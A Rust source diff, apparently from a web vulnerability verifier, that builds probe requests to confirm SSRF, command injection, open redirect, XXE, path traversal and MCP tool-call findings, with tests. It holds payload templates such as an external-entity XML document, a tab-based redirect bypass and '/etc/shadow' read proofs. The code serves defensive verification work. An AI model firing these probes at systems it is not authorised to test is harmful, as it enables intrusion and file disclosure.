 /// Rebuild a harmless control from the exact request that verified an SSRF finding. Static source
@@ -3022,6 +3635,40 @@ pub(super) fn rebinding_from_verified_ssrf(attempt: &Attempt, value: &str) -> Op
     replace_verified_ssrf_url(attempt, value, attempt.signal.clone())
 }
 
+/// The verified request with `url` in the place of its address: as the value, or within the markup that
+/// won.
+pub(super) fn verified_ssrf_at(
+    probe: &Probe,
+    attempt: &Attempt,
+    canary: &Canary,
+    url: &str,
+) -> Option<Attempt> {
+    if !matches!(probe.page, Some(PageInput::Markup { .. })) {
+        return rebinding_from_verified_ssrf(attempt, url);
+    }
+    let Signal::ServiceReached(token) = &attempt.signal else {
+        return None;
+    };
+    let own = canary.service_url_for_token(token);
+    let public = canary.public_service_url_for_token(token);
+    let with = |text: &str| {
+        let text = page_input::with_address(text, &own, url);
+        match &public {
+            Some(public) => page_input::with_address(&text, public, url),
+            None => text,
+        }
+    };
+    let changed = Attempt {
+        target: with(&attempt.target),
+        body: attempt.body.as_deref().map(with),
+        headers: (attempt.headers.iter())
+            .map(|(name, value)| (name.clone(), with(value)))
+            .collect(),
+        ..attempt.clone()
+    };
+    (changed != *attempt).then_some(changed)
+}
+
 fn replace_verified_ssrf_url(attempt: &Attempt, value: &str, signal: Signal) -> Option<Attempt> {
     let Signal::ServiceReached(token) = &attempt.signal else {
         return None;
@@ -3049,11 +3696,39 @@ pub(super) fn sibling_attempts(probe: &Probe, attempt: &Attempt, canary: &Canary
             .filter(|sibling| sibling != attempt)
             .collect();
     }
+    // The command behind each separator of a shell, a line end too, and in its place in quotes,
+    // with the kind of proof that the verified one gave.
+    if probe.class == VulnClass::CommandInjection {
+        let quoted = Probe {
+            cmd_quote: Some('"'),
+            ..probe.clone()
+        };
+        let kind = std::mem::discriminant(&attempt.signal);
+        let mut siblings = Vec::new();
+        for sibling in [probe, &quoted]
+            .map(|probe| attempts(probe, canary, 1))
+            .concat()
+        {
+            let other = std::mem::discriminant(&sibling.signal) == kind && sibling != *attempt;
+            if other && !siblings.contains(&sibling) {
+                siblings.push(sibling);
+            }
+        }
+        return siblings;
+    }
     match &attempt.signal {
+        // A repair must also stop a tab after the first `/`: a browser drops it and reads `//host`.
         Signal::RedirectsTo(host) => redirect_spellings(host)
-            .iter()
-            .filter_map(|value| {
-                replace_value_containing(attempt, host, value, attempt.signal.clone())
+            .into_iter()
+            .chain([format!("/\t/{host}/")])
+            .map(|value| (value, host.clone()))
+            // Past a check that asks for a listed text, only what carries one says something.
+            .chain(
+                (probe.loose_check.iter())
+                    .flat_map(|check| redirects_past(check, &canary.foreign_host())),
+            )
+            .filter_map(|(value, to)| {
+                replace_value_containing(attempt, host, &value, Signal::RedirectsTo(to))
             })
             .filter(|sibling| sibling != attempt)
             .collect(),
@@ -3094,7 +3769,8 @@ pub(super) fn replace_value_containing(
                 };
                 if current.contains(token) {
                     changed = true;
-                    format!("{name}={}", encode(value))
+                    let whole = in_text(&percent_decoded(current), token, value);
+                    format!("{name}={}", encode(&whole))
                 } else {
                     part.to_owned()
                 }
@@ -3136,6 +3812,18 @@ pub(super) fn replace_value_containing(
     })
 }
 
+/// The text of a field that holds `token`, with `value` instead: the whole of it, or, where the
+/// field is JSON text, the string in it, so that the request differs in nothing else.
+fn in_text(text: &str, token: &str, value: &str) -> String {
+    match serde_json::from_str::<serde_json::Value>(text) {
+        Ok(mut document) if document.is_object() || document.is_array() => {
+            replace_token_json_strings(&mut document, token, value, &mut false);
+            document.to_string()
+        }
+        _ => value.to_owned(),
+    }
+}
+
 fn replace_token_json_strings(
     value: &mut serde_json::Value,
     token: &str,
@@ -3144,7 +3832,7 @@ fn replace_token_json_strings(
 ) {
     match value {
         serde_json::Value::String(current) if current.contains(token) => {
-            *current = replacement.to_owned();
+            *current = in_text(current, token, replacement);
             *changed = true;
         }
         serde_json::Value::Array(values) => {
@@ -3169,7 +3857,8 @@ fn replace_token_form_value(body: &str, token: &str, value: &str, changed: &mut 
             };
             if current.contains(token) {
                 *changed = true;
-                format!("{name}={}", encode(value))
+                let whole = in_text(&percent_decoded(current), token, value);
+                format!("{name}={}", encode(&whole))
             } else {
                 part.to_owned()
             }
@@ -3200,10 +3889,12 @@ pub fn response_control(probe: &Probe) -> Attempt {
 /// An XML document declaring one external entity that resolves to `uri`, referenced as the root
 /// element's whole text.
 fn xxe_document(uri: &str) -> String {
-    format!(
-        "<?xml version=\"1.0\"?>\n<!DOCTYPE jss [<!ENTITY jss SYSTEM \"{uri}\">]>\n<jss>&jss;</jss>\n"
-    )
+    format!("{XML_START}\n<!DOCTYPE jss [<!ENTITY jss SYSTEM \"{uri}\">]>\n<jss>&jss;{XML_END}")
 }
+
+/// How each document of the verifier starts and ends.
+const XML_START: &str = "<?xml version=\"1.0\"?>";
+const XML_END: &str = "</jss>\n";
 
 /// A well-formed document without a DTD: what an XML endpoint's legitimate client sends.
 pub(super) const XXE_BENIGN_DOCUMENT: &str = "<?xml version=\"1.0\"?>\n<jss>jsspector</jss>\n";
@@ -3243,13 +3934,17 @@ fn place(probe: &Probe, verb: &'static str, value: &str, signal: Signal) -> Atte
     let mut target = probe.path.clone();
     let mut body = None;
     let mut headers = Vec::new();
-    match &probe.entry {
+    // A document that is uploaded has a field, if only the first of those that it is tried in.
+    let first = uploaded(probe).filter(|_| probe.entry == Entry::Body(None));
+    let first = first.and_then(|document| document.fields.first());
+    let in_a_file = first.map(|field| Entry::Body(Some(field.clone())));
+    match in_a_file.as_ref().unwrap_or(&probe.entry) {
         Entry::Query(name) => {
             let sep = if target.contains('?') { '&' } else { '?' };
-            target = format!("{target}{sep}{}={}", encode(name), encode(value));
+            target = format!("{target}{sep}{}", in_query(name, value));
             // The other query parameters the handler requires alongside this one.
             for (key, val) in &probe.siblings {
-                target = format!("{target}&{}={}", encode(key), encode(val));
+                target = format!("{target}&{}", in_query(key, val));
             }
         }
         // The document is the whole body (`parseXml(req.body)`): raw XML, never a JSON string.
@@ -3277,7 +3972,14 @@ fn place(probe: &Probe, verb: &'static str, value: &str, signal: Signal) -> Atte
                         &probe.siblings,
                     ),
                     // The field under test, plus the other body fields the handler requires.
-                    (Some(field), None) => json_object_fields(field, value, &probe.siblings),
+                    (Some(field), None) => match probe.mcp.as_ref().and_then(|m| m.within.as_ref())
+                    {
+                        // The tool takes a list or an object here, with the text inside.
+                        Some(within) => {
+                            json_object_holding(field, &within.holding(value), &probe.siblings)
+                        }
+                        None => json_object_fields(field, value, &probe.siblings),
+                    },
                     (None, _) => json_string(value),
                 });
                 headers.push(("Content-Type".to_owned(), "application/json".to_owned()));
@@ -3308,6 +4010,10 @@ fn place(probe: &Probe, verb: &'static str, value: &str, signal: Signal) -> Atte
     }
     // Any unfilled `{param}` slot gets its guard-pinned value, or a placeholder, so the route matches.
     target = fill_remaining(&target, &probe.path_fillers);
+    if probe.method == Method::Socket {
+        let paths = probe.gate_paths.iter();
+        headers.extend(paths.map(|path| (SOCKET_PATH.to_owned(), path.clone())));
+    }
     // Body fields a guard requires present when the payload rides a different request part: send them
     // as the JSON body so the request passes the guard and reaches the sink.
     if body.is_none()
@@ -3330,6 +4036,9 @@ fn place(probe: &Probe, verb: &'static str, value: &str, signal: Signal) -> Atte
     }
 }
 
+/// Not a header that is sent: a path at which a plain WebSocket server may take the connection.
+pub(super) const SOCKET_PATH: &str = "websocket-path";
+
 const MULTIPART_BOUNDARY: &str = "jsspector-form-boundary";
 const MULTIPART_FILE_CONTENTS: &str = "jsspector-upload";
 
@@ -3344,11 +4053,24 @@ fn multipart_body(
     value: &str,
 ) -> String {
     let mut parts: Vec<(String, String, bool)> = Vec::new();
-    if safe_multipart_name(target) {
-        parts.push((target.to_owned(), value.to_owned(), false));
+    let mut body = String::new();
+    if let Some(document) = &form.document {
+        if safe_multipart_name(target) {
+            body.push_str(&format!(
+                "--{MULTIPART_BOUNDARY}\r\nContent-Disposition: form-data; name=\"{target}\"; filename=\"{}\"\r\nContent-Type: text/xml\r\n\r\n{value}\r\n",
+                document.name
+            ));
+        }
+    } else {
+        for (name, value) in nested::parameters(target, value.into()) {
+            if safe_multipart_name(&name) {
+                parts.push((name, value, false));
+            }
+        }
     }
+    let target = nested::top(target);
     for field in &form.fields {
-        if field == target || !safe_multipart_name(field) {
+        if *field == target || !safe_multipart_name(field) {
             continue;
         }
         let file = form.file_fields.contains(field);
@@ -3359,13 +4081,13 @@ fn multipart_body(
                 .siblings
                 .iter()
                 .find(|(name, _)| name == field)
-                .map(|(_, value)| value.clone())
+                .map(|(_, value)| member_words(value))
                 .unwrap_or_else(|| "jsspector".to_owned())
         };
         parts.push((field.clone(), value, file));
     }
     for (field, value) in &probe.siblings {
-        if field == target
+        if *field == target
             || !safe_multipart_name(field)
             || parts.iter().any(|(name, _, _)| name == field)
         {
@@ -3377,12 +4099,11 @@ fn multipart_body(
             if file {
                 MULTIPART_FILE_CONTENTS.to_owned()
             } else {
-                value.clone()
+                member_words(value)
             },
             file,
         ));
     }
-    let mut body = String::new();
     for (name, value, file) in parts {
         body.push_str("--");
         body.push_str(MULTIPART_BOUNDARY);
@@ -3549,14 +4270,14 @@ fn json_fields(fields: &[(String, String)]) -> String {
         if i > 0 {
             out.push(',');
         }
-        out.push_str(&format!(
-            "\"{}\":\"{}\"",
-            json_escape(key),
-            json_escape(value)
-        ));
+        let value = match typed_member(value) {
+            Some(typed) => typed.to_string(),
+            None => json_string(value),
+        };
+        out.push_str(&format!("\"{}\":{value}", json_escape(key)));
     }
     out.push('}');
-    out
+    nested::in_place(out)
 }
 
 /// The proof text an `/etc/shadow` read is named by: the root account's entry starts with it.
@@ -3634,7 +4355,7 @@ pub fn reproduced(
         | Signal::InheritedMember { .. }
         | Signal::PersistedFields { .. }
         | Signal::ServedUpload { .. }
-        | Signal::ForgedTokenAccepted { .. } => false,
+        | Signal::ForgedTokenAccepted(_) => false,
     }
 }
 
@@ -3850,7 +4571,33 @@ fn route_literal_prefix(path: &str) -> &str {
     literal.trim_end_matches('/')
 }
 
-fn encode(text: &str) -> String {
+fn pair(name: &str, value: &str) -> String {
+    format!("{}={}", encode(name), encode(value))
+}
+
+/// The parameters of a query that carry `value` in the field `name` (see [`nested`]).
+pub(super) fn in_query(name: &str, value: &str) -> String {
+    let fields = nested::parameters(name, value.into()).into_iter();
+    let pairs: Vec<String> = fields.map(|(name, value)| pair(&name, &value)).collect();
+    pairs.join("&")
+}
+
+/// The parameters of a query that carry the MongoDB `operator` in the field `name`.
+fn operator_in_query(name: &str, operator: &str, value: serde_json::Value) -> String {
+    if !name.starts_with('/') {
+        let (list, text) = match &value {
+            serde_json::Value::Array(items) => ("[]", items.first()),
+            text => ("", Some(text)),
+        };
+        let text = text.and_then(serde_json::Value::as_str).unwrap_or_default();
+        return format!("{}[{operator}]{list}={}", encode(name), encode(text));
+    }
+    let fields = nested::parameters(name, serde_json::json!({ operator: value }));
+    let pairs: Vec<String> = fields.iter().map(|(name, text)| pair(name, text)).collect();
+    pairs.join("&")
+}
+
+pub(super) fn encode(text: &str) -> String {
     let mut out = String::with_capacity(text.len());
     for byte in text.bytes() {
         match byte {
@@ -3927,20 +4674,16 @@ fn json_string(value: &str) -> String {
     format!("\"{}\"", json_escape(value))
 }
 
-fn json_object(field: &str, value: &str) -> String {
-    format!("{{\"{}\":\"{}\"}}", json_escape(field), json_escape(value))
-}
-
 /// A JSON object of the field under test plus any sibling body fields (skipping any that would
 /// duplicate the field under test).
 fn json_object_fields(field: &str, value: &str, siblings: &[(String, String)]) -> String {
-    let base = json_object(field, value);
-    let extra: Vec<&(String, String)> = siblings.iter().filter(|(key, _)| key != field).collect();
-    if extra.is_empty() {
-        return base;
-    }
-    let mut out = base.trim_end_matches('}').to_owned();
-    for (key, val) in extra {
+    json_object_holding(field, &json_string(value), siblings)
+}
+
+/// [`json_object_fields`] for a field whose value is the JSON `value`.
+fn json_object_holding(field: &str, value: &str, siblings: &[(String, String)]) -> String {
+    let mut out = format!("{{\"{}\":{value}", json_escape(field));
+    for (key, val) in siblings.iter().filter(|(key, _)| key != field) {
         out.push_str(&format!(
             ",\"{}\":{}",
             json_escape(key),
@@ -3948,7 +4691,7 @@ fn json_object_fields(field: &str, value: &str, siblings: &[(String, String)]) -
         ));
     }
     out.push('}');
-    out
+    nested::in_place(out)
 }
 
 /// A JSON body whose array `field` holds one element object carrying `value` under `sink_key`, plus
@@ -3982,7 +4725,44 @@ fn json_array_element_body(
         ));
     }
     out.push('}');
-    out
+    nested::in_place(out)
+}
+
+/// Marks a sibling whose value is JSON as it stands: `true` and not the text `"true"`, the text `"1"`
+/// and not the number.
+const JSON_MEMBER: char = '\u{2}';
+
+/// The sibling value for a field whose text the handler reads with `JSON.parse`: an empty object,
+/// which stays text in a JSON body too. The space sets it apart from a filler that is an object.
+pub(super) const OBJECT_TEXT: &str = "{ }";
+
+/// The sibling value for a field whose validator asked for a boolean and refused text.
+pub(super) fn boolean_member(flag: bool) -> String {
+    json_member(&serde_json::Value::Bool(flag))
+}
+
+/// The sibling value for a field whose type is known, sent as exactly that.
+pub(super) fn json_member(value: &serde_json::Value) -> String {
+    format!("{JSON_MEMBER}{value}")
+}
+
+/// The value of a sibling that is marked as one of a known type.
+pub(super) fn typed_member(value: &str) -> Option<serde_json::Value> {
+    serde_json::from_str(value.trim().strip_prefix(JSON_MEMBER)?).ok()
+}
+
+/// The words of a sibling, for a form or a query, which have no types.
+pub(super) fn member_words(value: &str) -> String {
+    match typed_member(value) {
+        Some(serde_json::Value::String(text)) => text,
+        Some(other) => other.to_string(),
+        None => value.to_owned(),
+    }
+}
+
+/// The value of a sibling, as the request carries it.
+pub(super) fn sibling_value(value: &str) -> serde_json::Value {
+    serde_json::from_str(&json_member_value(value)).unwrap_or_else(|_| value.into())
 }
 
 /// A sibling value serialized as a JSON member value: a JSON literal (an array, object, or number, as
@@ -3998,8 +4778,12 @@ fn json_array_element_body(
 /// the numeric `1`, and a numeric filler keeps NoSQL numeric-field matching intact).
 fn json_member_value(value: &str) -> String {
     let trimmed = value.trim();
+    if let Some(json) = trimmed.strip_prefix(JSON_MEMBER) {
+        return json.to_owned();
+    }
     let is_literal = matches!(trimmed, "null")
-        || ((trimmed.starts_with('[') || trimmed.starts_with('{'))
+        || (trimmed != OBJECT_TEXT
+            && (trimmed.starts_with('[') || trimmed.starts_with('{'))
             && serde_json::from_str::<serde_json::Value>(trimmed).is_ok())
         || serde_json::from_str::<serde_json::Value>(trimmed)
             .map(|v| v.is_number())
@@ -4108,17 +4892,27 @@ pub fn extract_bearer_token(body: &str) -> Option<String> {
     None
 }
 
-/// `attempt` with a session credential attached: the minted token under the cookie the handler reads
-/// (`Cookie: <name>=<token>`) and, for handlers that read the token from the standard bearer header
+/// `attempt` with a session credential attached: its `cookies` (the minted token under the name the
+/// handler reads, `<name>=<token>`, and what the login set) and, for handlers that read the token from the standard bearer header
 /// instead, an `Authorization: Bearer` header. Both are additive and harmless to an endpoint that
 /// ignores one; together they satisfy the in-handler session lookup however it reads the credential.
-pub fn with_session(attempt: &Attempt, cookie: &str, token: &str) -> Attempt {
+pub fn with_session(attempt: &Attempt, cookies: &str, token: &str, others: &[String]) -> Attempt {
     let mut headers = attempt.headers.clone();
     headers.retain(|(k, _)| {
         !k.eq_ignore_ascii_case("cookie") && !k.eq_ignore_ascii_case("authorization")
     });
-    headers.push(("Cookie".to_owned(), format!("{cookie}={token}")));
+    if !cookies.is_empty() {
+        headers.push(("Cookie".to_owned(), cookies.to_owned()));
+    }
     headers.push(("Authorization".to_owned(), format!("Bearer {token}")));
+    for name in others {
+        if !headers
+            .iter()
+            .any(|(sent, _)| sent.eq_ignore_ascii_case(name))
+        {
+            headers.push((name.clone(), token.to_owned()));
+        }
+    }
     Attempt {
         headers,
         ..attempt.clone()
@@ -4138,41 +4932,50 @@ pub fn with_cookie(attempt: &Attempt, cookie_pair: &str) -> Attempt {
     }
 }
 
-/// The session `name=value` to carry from a login response's `Set-Cookie` headers, or `None` when
-/// none looks like a live session. Prefers a cookie whose name is session vocabulary (`auth`,
-/// `token`, `session`, `sid`, `jwt`); skips a cookie being cleared (`Max-Age=0` or a 1970 expiry) or
-/// with an empty value, which would carry no session.
+/// The cookies to carry from a login response's `Set-Cookie` headers, as a browser sends them back
+/// (`name=value; name=value`), or `None` when none looks like a live session. An app may look at more
+/// than one: that of the session, and that of its CSRF check. One whose name is session vocabulary
+/// (`auth`, `token`, `session`, `sid`, `jwt`) stands first. A cookie being cleared (`Max-Age=0` or a
+/// 1970 expiry) or with an empty value carries nothing, and a CSRF token alone is no session.
 pub fn session_cookie_pair(set_cookies: &[String]) -> Option<String> {
-    let mut fallback: Option<String> = None;
+    let mut alive: Vec<(&str, &str)> = Vec::new();
     for header in set_cookies {
         let pair = header.split(';').next().unwrap_or("").trim();
         let Some((name, value)) = pair.split_once('=') else {
             continue;
         };
-        let name = name.trim();
-        let value = value.trim();
-        if name.is_empty() || value.is_empty() {
-            continue;
-        }
+        let (name, value) = (name.trim(), value.trim());
+        // The last one of a name is the one that a browser keeps.
+        alive.retain(|(known, _)| *known != name);
         let lower = header.to_ascii_lowercase();
-        let cleared = lower.contains("max-age=0")
+        let cleared = value.is_empty()
+            || lower.contains("max-age=0")
             || lower.contains("expires=thu, 01 jan 1970")
             || lower.contains("expires=thu, 01-jan-1970");
-        if cleared {
-            continue;
-        }
-        let name_lc = name.to_ascii_lowercase();
-        let session_like = ["auth", "token", "session", "sid", "jwt", "connect.sid"]
-            .iter()
-            .any(|needle| name_lc.contains(needle));
-        if session_like {
-            return Some(format!("{name}={value}"));
-        }
-        if fallback.is_none() {
-            fallback = Some(format!("{name}={value}"));
+        if !name.is_empty() && !cleared {
+            alive.push((name, value));
         }
     }
-    fallback
+    let rank = |name: &str| {
+        let lower = name.to_ascii_lowercase();
+        let session_like = ["auth", "token", "session", "sid", "jwt"]
+            .iter()
+            .any(|needle| lower.contains(needle));
+        match (super::reach::names_a_form_token(name), session_like) {
+            (true, _) => 2,
+            (false, true) => 0,
+            (false, false) => 1,
+        }
+    };
+    if alive.iter().all(|(name, _)| rank(name) == 2) {
+        return None;
+    }
+    alive.sort_by_key(|(name, _)| rank(name));
+    let pairs: Vec<String> = alive
+        .iter()
+        .map(|(name, value)| format!("{name}={value}"))
+        .collect();
+    Some(pairs.join("; "))
 }
 
 /// First-run default credentials to try against a login route for a framework-gated sink, in order.
@@ -4193,23 +4996,16 @@ pub fn default_login_post(path: &str, password: &str) -> Attempt {
 /// A form-urlencoded twin of a JSON-body `attempt`, or `None` when the attempt carries no flat JSON
 /// object body. Some Express apps mount `express.urlencoded` before a route but the JSON body parser
 /// only after it (so the route reads `req.body` from a form submission, never from JSON); sending the
-/// same fields as `application/x-www-form-urlencoded` reaches the handler in that layout. Only flat
-/// string-valued objects convert; a nested or non-object body has no faithful urlencoded form and is
-/// skipped.
+/// same fields as `application/x-www-form-urlencoded` reaches the handler in that layout. A nested
+/// object is written as the extended parser reads it (`options[dir]=x`); a body that is no object has
+/// no urlencoded form and is skipped.
 pub fn urlencoded_twin(attempt: &Attempt) -> Option<Attempt> {
     let body = attempt.body.as_deref()?;
     let value: serde_json::Value = serde_json::from_str(body).ok()?;
-    let obj = value.as_object()?;
-    let mut pairs = Vec::new();
-    for (k, v) in obj {
-        let s = match v {
-            serde_json::Value::String(s) => s.clone(),
-            serde_json::Value::Number(n) => n.to_string(),
-            serde_json::Value::Bool(b) => b.to_string(),
-            _ => return None,
-        };
-        pairs.push(format!("{}={}", encode(k), encode(&s)));
-    }
+    value.as_object()?;
+    let mut fields = Vec::new();
+    nested::flatten(&value, String::new(), &mut fields);
+    let pairs: Vec<String> = fields.iter().map(|(name, text)| pair(name, text)).collect();
     let mut headers: Vec<(String, String)> = attempt
         .headers
         .iter()
@@ -4324,11 +5120,39 @@ fn json_escape(text: &str) -> String {
 }
 
 #[cfg(test)]
-mod tests {
+pub(super) mod tests {
     use super::super::plan::{
         AppendedParam, Entry, Method, MultipartForm, Probe, SqlColumn, SqlDelete, SqlPlan,
     };
     use super::*;
+
+    /// Every argument of a tool call has exactly the type that the tool's schema asks for: a yes is
+    /// no text, a text that looks like a number stays one, and a list holds the payload inside.
+    #[test]
+    fn a_tool_call_has_the_types_of_its_schema() {
+        use super::super::mcp::{McpHints, McpTool, candidates};
+        let tool = McpTool {
+            name: "edit".to_owned(),
+            schema: serde_json::json!({"type":"object","required":["paths","force","level","tags"],"properties":{
+                "paths":{"type":"array","items":{"type":"string"}},
+                "force":{"type":"boolean"},"level":{"enum":["1","2"]},
+                "tags":{"type":"array","items":{"type":"string"}}}}),
+        };
+        let mut probe = Probe::call(
+            Method::Mcp,
+            "edit".to_owned(),
+            Entry::Body(Some("paths".to_owned())),
+            VulnClass::PathTraversal,
+        );
+        probe.mcp = Some(McpHints::default());
+        let call = candidates(&probe, &[tool]).unwrap().remove(0);
+        let attempt = place(&call, "MCP", "../\"x\"", Signal::InResponse);
+        let sent: serde_json::Value = serde_json::from_str(&attempt.body.unwrap()).unwrap();
+        assert_eq!(
+            sent,
+            serde_json::json!({"paths":["../\"x\""],"force":true,"level":"1","tags":["jsspector"]})
+        );
+    }
 
     #[test]
     fn learned_profiles_rank_only_the_matching_proof_family() {
@@ -4384,6 +5208,47 @@ mod tests {
             "/api/read?mode=full&url=http%3A%2F%2Fpublic.callback.satori.ci%2Fcontrol-token"
         );
         assert_eq!(benign.signal, Signal::InResponse);
+    }
+
+    #[test]
+    fn a_request_without_the_value_keeps_everything_else() {
+        let mut probe = probe(
+            VulnClass::PathTraversal,
+            "/{lang}/page",
+            Entry::Query("a b".to_owned()),
+        );
+        probe.path_fillers = vec![("lang".to_owned(), "en".to_owned())];
+        let without = |probe: &Probe| without_value(probe).unwrap();
+        assert_eq!(without(&probe).target, "/en/page");
+        probe.siblings = vec![
+            ("kind".to_owned(), "x y".to_owned()),
+            ("a".to_owned(), "b".to_owned()),
+        ];
+        assert_eq!(without(&probe).target, "/en/page?kind=x%20y&a=b");
+        assert_eq!(without(&probe).body, None);
+
+        probe.entry = Entry::Header("x-file".to_owned());
+        let headers = benign_with_value(&probe, "a.txt").headers;
+        assert_eq!(without(&probe).headers, headers[1..]);
+        assert_eq!(without(&probe).target, "/en/page");
+
+        probe.entry = Entry::Body(Some("file".to_owned()));
+        probe.method = Method::Post;
+        let bare = without(&probe);
+        assert_eq!(bare.body.as_deref(), Some(r#"{"kind":"x y","a":"b"}"#));
+        assert_eq!(bare.headers, benign_with_value(&probe, "a.txt").headers);
+        assert_eq!(bare.verb, "POST");
+
+        // The path itself: the page where it starts.
+        probe.entry = Entry::Url;
+        for (route, page) in [("/", "/"), ("/{*}", "/"), ("/docs/{*}", "/docs/")] {
+            probe.path = route.to_owned();
+            assert_eq!(without(&probe).target, page, "{route}");
+        }
+        for always in [Entry::PathParam("lang".to_owned()), Entry::Body(None)] {
+            probe.entry = always;
+            assert_eq!(without_value(&probe), None);
+        }
     }
 
     #[test]
@@ -4513,7 +5378,12 @@ mod tests {
             headers: vec![("Content-Type".to_owned(), "application/json".to_owned())],
             signal: Signal::ServiceReached("tok".to_owned()),
         };
-        let with = with_session(&attempt, "token", "eyJhbGci.eyJkYXRh.c2ln");
+        let with = with_session(
+            &attempt,
+            "token=eyJhbGci.eyJkYXRh.c2ln",
+            "eyJhbGci.eyJkYXRh.c2ln",
+            &[],
+        );
         assert!(
             with.headers
                 .iter()
@@ -4523,6 +5393,14 @@ mod tests {
             with.headers
                 .iter()
                 .any(|(k, v)| k == "Authorization" && v == "Bearer eyJhbGci.eyJkYXRh.c2ln")
+        );
+        // A gate that reads no cookie gets none, and not one without a name.
+        let with_a_header_only = with_session(&attempt, "", "eyJhbGci.eyJkYXRh.c2ln", &[]);
+        assert!(
+            with_a_header_only
+                .headers
+                .iter()
+                .all(|(name, _)| name != "Cookie")
         );
         let form = urlencoded_twin(&with).expect("flat JSON object converts to a form body");
         assert_eq!(
@@ -4540,8 +5418,8 @@ mod tests {
 
     #[test]
     fn framework_login_session_is_captured_from_set_cookie_and_carried_back() {
-        // A login's `Set-Cookie` issuing a session is the credential carried back; a cleared cookie or
-        // an unrelated preference cookie is not mistaken for the session.
+        // A login's `Set-Cookie` issuing a session is the credential carried back, with the others that
+        // a browser keeps behind it; a cleared cookie is none of them.
         let cookies = vec![
             "theme=dark; Path=/".to_owned(),
             "old=; Path=/; Max-Age=0".to_owned(),
@@ -4549,8 +5427,20 @@ mod tests {
         ];
         assert_eq!(
             session_cookie_pair(&cookies).as_deref(),
-            Some("auth_token=eyJhbGci.eyJkYXRh.c2ln")
+            Some("auth_token=eyJhbGci.eyJkYXRh.c2ln; theme=dark")
         );
+        // The token of a CSRF check has a name like a session's, and is none.
+        let both = [
+            "XSRF-TOKEN=ab12; Path=/",
+            "accessToken=s%3Aone.two; HttpOnly",
+        ]
+        .map(str::to_owned);
+        assert_eq!(
+            session_cookie_pair(&both).as_deref(),
+            Some("accessToken=s%3Aone.two; XSRF-TOKEN=ab12")
+        );
+        let [alone, _] = both;
+        assert_eq!(session_cookie_pair(&[alone]), None);
         // Only a cleared/empty cookie present: nothing to carry.
         assert_eq!(session_cookie_pair(&["sid=; Max-Age=0".to_owned()]), None);
 
@@ -4605,6 +5495,22 @@ mod tests {
     }
 
     #[test]
+    fn an_object_in_text_stays_text_in_a_json_body() {
+        // A handler that does `JSON.parse(req.body.message)` needs the text of an object, where one
+        // whose validator asks for an object needs the object.
+        let body = json_object_fields(
+            "target",
+            "x",
+            &[
+                ("message".to_owned(), OBJECT_TEXT.to_owned()),
+                ("options".to_owned(), "{}".to_owned()),
+            ],
+        );
+        assert!(body.contains("\"message\":\"{ }\""), "{body}");
+        assert!(body.contains("\"options\":{}"), "{body}");
+    }
+
+    #[test]
     fn a_climbed_read_has_an_absolute_variant_placed_the_same_way() {
         let canary = Canary::new("jsstest".to_owned());
         for (path, entry, carried) in [
@@ -4649,7 +5555,49 @@ mod tests {
         }
     }
 
-    fn probe(class: VulnClass, path: &str, entry: Entry) -> Probe {
+    #[test]
+    fn a_field_of_a_known_type_is_written_as_the_body_takes_it() {
+        let canary = Canary::new("tok".to_owned());
+        let bodies = |class: VulnClass, change: fn(&mut Probe)| -> Vec<String> {
+            let mut probe = probe(class, "/api/files", Entry::Body(Some("file".to_owned())));
+            probe.method = Method::Post;
+            let typed = [
+                ("folderId", serde_json::json!("12")),
+                ("public", serde_json::json!(true)),
+            ];
+            probe.siblings = typed
+                .map(|(name, value)| (name.to_owned(), json_member(&value)))
+                .into();
+            change(&mut probe);
+            let attempts = attempts(&probe, &canary, 1).into_iter();
+            attempts.filter_map(|attempt| attempt.body).collect()
+        };
+        let whole = |bodies: Vec<String>, wanted: [&str; 2]| {
+            assert!(!bodies.is_empty());
+            for body in bodies {
+                assert!(!body.contains(JSON_MEMBER), "{body:?}");
+                assert!(wanted.iter().all(|part| body.contains(part)), "{body}");
+            }
+        };
+        // The parts of an upload are words.
+        let part = [
+            "name=\"folderId\"\r\n\r\n12\r\n",
+            "name=\"public\"\r\n\r\ntrue\r\n",
+        ];
+        whole(bodies(VulnClass::UnrestrictedUpload, |_| {}), part);
+        let json = ["\"folderId\":\"12\"", "\"public\":true"];
+        whole(bodies(VulnClass::MassAssignment, |_| {}), json);
+        whole(bodies(VulnClass::Ssrf, |_| {}), json);
+        // The value goes into the path, and the fields that were beside it are the whole body.
+        let beside = |probe: &mut Probe| {
+            probe.entry = Entry::Query("file".to_owned());
+            probe.body_requires = std::mem::take(&mut probe.siblings);
+        };
+        whole(bodies(VulnClass::Ssrf, beside), json);
+        assert_eq!(member_words("plain"), "plain");
+    }
+
+    pub(in crate::verify) fn probe(class: VulnClass, path: &str, entry: Entry) -> Probe {
         Probe {
             method: Method::Get,
             path: path.to_owned(),
@@ -4681,6 +5629,7 @@ mod tests {
             alt_paths: Vec::new(),
             auth: None,
             multipart: None,
+            through: Through::Nothing,
             cmd_quote: None,
             cmd_dir_segment: false,
             nosql_lookup: false,
@@ -4688,12 +5637,14 @@ mod tests {
             nosql_mutates: false,
             decode_base64: None,
             allow_tokens: Vec::new(),
+            loose_check: None,
             stored_write: None,
             query_dispatch: Vec::new(),
             text_wrap: None,
             mcp: None,
             element_body: None,
             token_forge: None,
+            page: None,
         }
     }
 
@@ -4829,6 +5780,15 @@ mod tests {
     }
 
     #[test]
+    fn a_listing_is_replayed_with_the_entry_of_its_own_proof() {
+        let canary = Canary::new("jsstest".to_owned());
+        assert_eq!(canary.listing_nonce(&canary.listing_token(1), 2), Some(1));
+        assert_eq!(canary.listing_nonce(&canary.listing_token(2), 2), Some(2));
+        assert_eq!(canary.listing_nonce(&canary.listing_token(3), 2), None);
+        assert_eq!(canary.listing_nonce("jsstest-1", 2), None);
+    }
+
+    #[test]
     fn a_query_directory_listing_climbs_to_the_planted_dir() {
         let canary = Canary::new("tok".to_owned());
         // `app.all('/files', ...)` reads `req.query.path` and lists it with `fs.readdirSync`; the
@@ -4884,19 +5844,16 @@ mod tests {
             delete_oracle(&p, &canary, 7).expect("a path-param removal sink has an oracle");
         // The target sits outside the base directory (under the planted-canary root) and ends in the
         // handler's own appended segment; the control is a sibling the request never names.
-        assert!(
-            oracle
-                .target_path
-                .starts_with(&format!("/tmp/{PLANTED_DIR}/"))
-        );
-        assert!(oracle.target_path.ends_with("/SKILL.md"));
+        let target = &oracle.targets[0].path;
+        assert!(target.starts_with(&format!("/tmp/{PLANTED_DIR}/")));
+        assert!(target.ends_with("/SKILL.md"));
         assert!(oracle.control_path.starts_with(&oracle.dir));
-        assert_ne!(oracle.target_path, oracle.control_path);
+        assert_ne!(*target, oracle.control_path);
+        assert_eq!((oracle.targets.len(), oracle.present.len()), (1, 1));
